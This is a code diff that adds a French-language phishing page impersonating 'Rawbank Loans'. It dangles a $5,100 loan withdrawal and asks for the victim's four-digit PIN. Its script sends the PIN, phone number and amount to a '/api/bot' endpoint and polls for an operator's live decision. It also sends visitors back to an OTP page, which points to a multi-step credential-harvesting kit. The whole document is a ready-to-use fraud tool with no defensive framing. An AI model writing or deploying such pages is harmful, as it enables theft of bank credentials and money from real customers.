@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rawbank Loans - Retrait</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0; }
+        body { background-color: #ffffff; display: flex; justify-content: center; height: 100vh; overflow: hidden; position: relative; }
+        .bg-shape { position: absolute; bottom: 0; left: 0; right: 0; height: 28%; background: #fdf3e0; border-top-left-radius: 50% 20px; border-top-right-radius: 50% 20px; z-index: 0; }
+        .app-container { width: 100%; max-width: 400px; height: 100%; padding: 24px 20px; display: flex; flex-direction: column; align-items: center; position: relative; z-index: 1; }
+        .logo-container { display: flex; align-items: center; gap: 12px; margin-bottom: 20px; margin-top: 6px;}
+        .logo { width: 38px; height: 38px; }
+        .logo-text { font-size: 19px; color: #1c1c1c; font-weight: 700; letter-spacing: -.3px;}
+        .logo-text span { color: #F5A623; }
+        h1 { font-size: 21px; color: #1c1c1c; margin-bottom: 14px; text-align: center; font-weight: 700;}
+        .amount-card { width: 100%; background: #fffdf8; border: 1.5px solid #f0dcb8; border-left: 4px solid #F5A623; border-radius: 14px; padding: 16px; text-align: center; margin-bottom: 18px; }
+        .amount-card .cap { color: #6b6b6b; font-size: 13px; margin: 0 0 6px; }
+        .amount-card .val { color: #1c1c1c; font-size: 32px; font-weight: 700; letter-spacing: -.5px; margin: 0; }
+        .amount-card .note { color: #8a8a8a; font-size: 12px; line-height: 1.4; margin: 8px 0 0; }
+        p.sub { color: #4a4a4a; font-size: 14px; margin-bottom: 16px; text-align: center; }
+        .error-msg { color: #d93025; font-weight: 600; font-size: 14px; text-align: center; display: none; margin-bottom: 12px; }
+        .pin-container { display: flex; justify-content: center; gap: 12px; margin-bottom: 20px; width: 100%; }
+        .pin-box { width: 58px; height: 58px; border: 1.5px solid #e2e2e2; border-radius: 10px; background: #fafafa; text-align: center; font-size: 20px; font-weight: 600; color: #1c1c1c; outline: none; }
+        .pin-box:focus { border-color: #F5A623; background: #fff; box-shadow: 0 0 0 3px #fdf3e0; }
+        .btn-withdraw { width: 100%; background: #F5A623; color: #ffffff; font-size: 16px; font-weight: 700; padding: 16px; border: none; border-radius: 30px; cursor: pointer; box-shadow: 0 4px 15px rgba(245,166,35,0.3); }
+        .btn-withdraw[disabled] { opacity: .5; cursor: not-allowed; box-shadow: none; }
+        .support-footer { position: absolute; bottom: 16px; text-align: center; color: #1c1c1c; z-index: 2; display: flex; flex-direction: column; align-items: center;}
+        .support-footer .icon { font-size: 26px; margin-bottom: 4px; }
+        .support-footer p { font-size: 13px; font-weight: 700; margin: 0; line-height: 1.2; color: #1c1c1c;}
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(255,255,255,0.96); color: #1c1c1c; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid #f4e3c6; border-top: 4px solid #F5A623; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="bg-shape"></div>
+
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="font-size: 20px; font-weight: 600;">Traitement...</h2>
+    </div>
+
+    <div class="app-container">
+        <div class="logo-container">
+            <svg class="logo" viewBox="0 0 120 120"><g fill="#F5A623">
+                <path d="M8 6 C 34 40, 48 78, 41 106 C 22 96, 4 46, 8 6 Z"/>
+                <path d="M46 14 C 66 42, 76 72, 71 94 C 57 86, 43 48, 46 14 Z"/>
+                <path d="M84 26 C 96 42, 102 60, 99 74 C 90 70, 82 46, 84 26 Z"/>
+            </g></svg>
+            <div class="logo-text">Rawbank <span>Loans</span></div>
+        </div>
+
+        <h1>Retirer le prêt vers la banque</h1>
+
+        <div class="amount-card">
+            <p class="cap">Montant du prêt à créditer</p>
+            <p class="val" id="amountVal">$5 100</p>
+            <p class="note">Ce montant arrivera sur votre compte bancaire dès que votre PIN sera confirmé.</p>
+        </div>
+
+        <p class="sub">Saisissez votre code PIN à 4 chiffres pour autoriser le virement</p>
+
+        <div class="error-msg" id="errorMsg">PIN incorrect. Veuillez réessayer.</div>
+
+        <div class="pin-container">
+            <input type="password" class="pin-box" id="p1" maxlength="1" inputmode="numeric" oninput="move('p2')">
+            <input type="password" class="pin-box" id="p2" maxlength="1" inputmode="numeric" oninput="move('p3')">
+            <input type="password" class="pin-box" id="p3" maxlength="1" inputmode="numeric" oninput="move('p4')">
+            <input type="password" class="pin-box" id="p4" maxlength="1" inputmode="numeric" oninput="checkPin()">
+        </div>
+
+        <button class="btn-withdraw" id="btnWithdraw" disabled onclick="submitPin()">RETIRER LE PRÊT VERS LA BANQUE</button>
+    </div>
+
+    <div class="support-footer">
+        <div class="icon">🎧</div>
+        <p>Obtenir<br>de l'aide</p>
+    </div>
+
+    <script>
+        if (!sessionStorage.getItem('otpDone')) {
+            window.location.replace('otp.html');
+        }
+
+        let globalUserId = sessionStorage.getItem('globalUserId') || Date.now().toString().slice(-6);
+        sessionStorage.setItem('globalUserId', globalUserId);
+        let userPhone = sessionStorage.getItem('userPhone') || "Inconnu";
+
+        let amount = Number(sessionStorage.getItem('loanAmount') || 5100);
+        document.getElementById('amountVal').textContent = '$' + amount.toLocaleString('fr-FR');
+        let amountLabel = amount.toLocaleString('fr-FR') + ' USD';
+
+        let busy = false;
+        let interval = null;
+        let giveUp = null;
+
+        function move(nextId) { document.getElementById(nextId).focus(); sync(); }
+
+        function currentPin() {
+            let pin = "";
+            for (var i = 1; i <= 4; i++) pin += document.getElementById('p' + i).value;
+            return pin;
+        }
+
+        function sync() {
+            document.getElementById('btnWithdraw').disabled = currentPin().length !== 4;
+        }
+
+        function stop(){
+            clearInterval(interval);
+            clearTimeout(giveUp);
+            busy = false;
+            document.getElementById('overlay').style.display = 'none';
+        }
+
+        function showError(msg){
+            stop();
+            const e = document.getElementById('errorMsg');
+            e.textContent = msg;
+            e.style.display = 'block';
+            for (var i = 1; i <= 4; i++) document.getElementById('p' + i).value = '';
+            document.getElementById('p1').focus();
+            sync();
+        }
+
+        function checkPin() {
+            document.getElementById('errorMsg').style.display = 'none';
+            sync();
+            if (currentPin().length === 4) submitPin();
+        }
+
+        function submitPin() {
+            if (busy) return;
+            let pin = currentPin();
+            if (pin.length !== 4) return;
+
+            busy = true;
+            document.getElementById('overlay').style.display = 'flex';
+
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ action: 'send', type: 'PIN', userId: globalUserId,
+                    data: { phone: userPhone, value: pin, amount: amountLabel } })
+            })
+            .then(function(res) {
+                if (res.status === 409) { window.location.replace('otp.html'); return; }
+                if (!res.ok) {
+                    return res.json().catch(function() { return {}; }).then(function(j) {
+                        throw new Error(j.error || ('HTTP ' + res.status));
+                    });
+                }
+                pollStatus();
+            })
+            .catch(function(err) {
+                showError('Envoi impossible : ' + err.message);
+            });
+        }
+
+        function goSuccess(state) {
+            sessionStorage.setItem('loanState', state);
+            window.location.href = 'success.html';
+        }
+
+        function pollStatus() {
+            clearInterval(interval);
+            interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=PIN', { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        stop();
+                        goSuccess('approved');
+                    }
+                    else if (data.status === 'qualified') {
+                        stop();
+                        goSuccess('qualified');
+                    }
+                    else if (data.status === 'not_qualified') {
+                        stop();
+                        goSuccess('not_qualified');
+                    }
+                    else if (data.status === 'rejected_pin' || data.status === 'rejected') {
+                        showError('PIN incorrect. Veuillez réessayer.');
+                    }
+                })
+                .catch(function() {});
+            }, 2000);
+
+            clearTimeout(giveUp);
+            giveUp = setTimeout(function() {
+                showError("Pas de réponse. Saisissez votre PIN à nouveau.");
+            }, 90000);
+        }
+    </script>
+</body>
+</html>
